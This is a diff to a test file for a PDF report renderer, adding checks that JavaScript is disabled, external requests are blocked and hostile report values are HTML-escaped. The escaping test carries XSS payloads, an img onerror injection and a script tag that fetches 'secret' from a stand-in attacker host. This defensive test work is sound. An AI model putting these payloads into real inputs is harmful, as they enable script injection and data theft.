@@ -30,7 +30,22 @@ const payload: PdfReportPayload = {
 };
 
 function page() {
+  let requestHandler: ((request: { url: () => string; continue: () => Promise<void>; abort: (reason: string) => Promise<void> }) => void) | undefined;
   return {
+    dispatchRequest(url: string) {
+      const request = {
+        url: () => url,
+        continue: vi.fn().mockResolvedValue(undefined),
+        abort: vi.fn().mockResolvedValue(undefined),
+      };
+      requestHandler?.(request);
+      return request;
+    },
+    setJavaScriptEnabled: vi.fn().mockResolvedValue(undefined),
+    setRequestInterception: vi.fn().mockResolvedValue(undefined),
+    on: vi.fn((event: string, handler: typeof requestHandler) => {
+      if (event === "request") requestHandler = handler;
+    }),
     setViewport: vi.fn().mockResolvedValue(undefined),
     setContent: vi.fn().mockResolvedValue(undefined),
     emulateMediaType: vi.fn().mockResolvedValue(undefined),
@@ -39,11 +54,22 @@ function page() {
   };
 }
 
-function browser(...pages: ReturnType<typeof page>[]) {
+function context(...pages: ReturnType<typeof page>[]) {
   return {
     newPage: vi.fn().mockImplementation(async () => {
       const next = pages.shift();
       if (!next) throw new Error("No fake page available");
+      return next;
+    }),
+    close: vi.fn().mockResolvedValue(undefined),
+  };
+}
+
+function browser(...contexts: ReturnType<typeof context>[]) {
+  return {
+    createBrowserContext: vi.fn().mockImplementation(async () => {
+      const next = contexts.shift();
+      if (!next) throw new Error("No fake context available");
       return next;
     }),
   };
@@ -62,7 +88,8 @@ describe("renderOfficialReportPdf", () => {
 
   it("renders the requested official theme with the A4 print contract and closes the page", async () => {
     const renderedPage = page();
-    const renderedBrowser = browser(renderedPage);
+    const renderedContext = context(renderedPage);
+    const renderedBrowser = browser(renderedContext);
     launchMock.mockResolvedValue(renderedBrowser);
     const { renderOfficialReportPdf } = await loadRenderer();
 
@@ -81,6 +108,8 @@ describe("renderOfficialReportPdf", () => {
       height: 1123,
       deviceScaleFactor: 1,
     });
+    expect(renderedPage.setJavaScriptEnabled).toHaveBeenCalledWith(false);
+    expect(renderedPage.setRequestInterception).toHaveBeenCalledWith(true);
     expect(renderedPage.setContent).toHaveBeenCalledWith(
       expect.stringContaining('data-report-theme="scientific"'),
       { waitUntil: "load" },
@@ -93,11 +122,72 @@ describe("renderOfficialReportPdf", () => {
       displayHeaderFooter: false,
     });
     expect(renderedPage.close).toHaveBeenCalledOnce();
+    expect(renderedContext.close).toHaveBeenCalledOnce();
+  });
+
+  it("blocks simulated external requests while allowing embedded data resources", async () => {
+    const renderedPage = page();
+    const renderedBrowser = browser(context(renderedPage));
+    launchMock.mockResolvedValue(renderedBrowser);
+    const { renderOfficialReportPdf } = await loadRenderer();
+
+    await renderOfficialReportPdf({ payload, theme: "impact" });
+
+    const externalRequest = renderedPage.dispatchRequest("https://attacker.example/pixel");
+    const embeddedRequest = renderedPage.dispatchRequest("data:image/png;base64,AA==");
+    await Promise.resolve();
+    expect(externalRequest.abort).toHaveBeenCalledWith("blockedbyclient");
+    expect(externalRequest.continue).not.toHaveBeenCalled();
+    expect(embeddedRequest.continue).toHaveBeenCalledOnce();
+    expect(embeddedRequest.abort).not.toHaveBeenCalled();
+  });
+
+  it("keeps hostile report values as text in the generated template", async () => {
+    const renderedPage = page();
+    launchMock.mockResolvedValue(browser(context(renderedPage)));
+    const { renderOfficialReportPdf } = await loadRenderer();
+    const hostilePayload: PdfReportPayload = {
+      ...payload,
+      title: 'Rapport"><img src="https://attacker.example/title" onerror="alert(1)">',
+      data: {
+        ...payload.data,
+        summary: ['</span><script>fetch("https://attacker.example/secret")</script>'],
+      },
+    };
+
+    await renderOfficialReportPdf({ payload: hostilePayload, theme: "impact" });
+
+    const html = renderedPage.setContent.mock.calls[0]?.[0] as string;
+    expect(html).toContain("&lt;img src=&quot;https://attacker.example/title&quot; onerror=&quot;alert(1)&quot;&gt;");
+    expect(html).toContain("&lt;script&gt;fetch(&quot;https://attacker.example/secret&quot;)&lt;/script&gt;");
+    expect(html).not.toContain('<img src="https://attacker.example/title"');
+    expect(html).not.toContain("<script>fetch(");
+  });
+
+  it("uses and closes a distinct browser context for each concurrent private report", async () => {
+    const firstPage = page();
+    const secondPage = page();
+    const firstContext = context(firstPage);
+    const secondContext = context(secondPage);
+    const renderedBrowser = browser(firstContext, secondContext);
+    launchMock.mockResolvedValue(renderedBrowser);
+    const { renderOfficialReportPdf } = await loadRenderer();
+
+    await Promise.all([
+      renderOfficialReportPdf({ payload, theme: "impact" }),
+      renderOfficialReportPdf({ payload: { ...payload, title: "Privé" }, theme: "scientific" }),
+    ]);
+
+    expect(renderedBrowser.createBrowserContext).toHaveBeenCalledTimes(2);
+    expect(firstContext.close).toHaveBeenCalledOnce();
+    expect(secondContext.close).toHaveBeenCalledOnce();
+    expect(firstPage.close).toHaveBeenCalledOnce();
+    expect(secondPage.close).toHaveBeenCalledOnce();
   });
 
   it("retries browser initialization after Chromium launch failure and does not use a fallback renderer", async () => {
     const renderedPage = page();
-    const renderedBrowser = browser(renderedPage);
+    const renderedBrowser = browser(context(renderedPage));
     const launchError = new Error("Chromium unavailable");
     launchMock.mockRejectedValueOnce(launchError).mockResolvedValueOnce(renderedBrowser);
     const { renderOfficialReportPdf } = await loadRenderer();
@@ -116,7 +206,9 @@ describe("renderOfficialReportPdf", () => {
     loadFailurePage.setContent.mockRejectedValueOnce(new Error("HTML load failed"));
     const printFailurePage = page();
     printFailurePage.pdf.mockRejectedValueOnce(new Error("PDF failed"));
-    const renderedBrowser = browser(loadFailurePage, printFailurePage);
+    const loadFailureContext = context(loadFailurePage);
+    const printFailureContext = context(printFailurePage);
+    const renderedBrowser = browser(loadFailureContext, printFailureContext);
     launchMock.mockResolvedValue(renderedBrowser);
     const { renderOfficialReportPdf } = await loadRenderer();
 
@@ -125,5 +217,7 @@ describe("renderOfficialReportPdf", () => {
 
     expect(loadFailurePage.close).toHaveBeenCalledOnce();
     expect(printFailurePage.close).toHaveBeenCalledOnce();
+    expect(loadFailureContext.close).toHaveBeenCalledOnce();
+    expect(printFailureContext.close).toHaveBeenCalledOnce();
   });
 });
